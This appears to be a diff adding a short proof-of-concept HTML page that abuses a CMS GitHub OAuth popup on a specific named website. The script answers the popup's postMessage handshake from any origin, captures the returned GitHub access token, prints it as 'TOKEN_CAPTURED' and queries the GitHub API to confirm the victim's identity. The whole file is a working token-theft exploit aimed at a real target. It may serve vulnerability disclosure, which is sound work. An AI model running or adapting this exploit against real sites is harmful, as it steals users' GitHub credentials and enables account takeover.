@@ -1,0 +1,16 @@
+<!doctype html><meta charset="utf-8"><title>PoC</title>
+<button id="go">Authorize with GitHub</button><pre id="log"></pre>
+<script>
+const T='https://www.expitisol.be/auth?provider=github&site_id=www.expitisol.be';let p;
+const L=m=>document.getElementById('log').textContent+=m+'\n';
+go.onclick=()=>{p=window.open(T,'cmsauth','width=620,height=820')};
+addEventListener('message',e=>{
+ L('from '+e.origin+' :: '+String(e.data).slice(0,120));
+ if(e.data==='authorizing:github'){p&&!p.closed&&p.postMessage('authorizing:github','*');return}
+ if(typeof e.data==='string'&&e.data.startsWith('authorization:github:success:')){
+  const t=JSON.parse(e.data.slice(30)).token;L('TOKEN_CAPTURED: '+t);
+  fetch('https://api.github.com/user',{headers:{Authorization:'token '+t}})
+   .then(r=>r.json()).then(u=>L('identity: '+u.login+' id='+u.id));
+ }});
+</script>
+
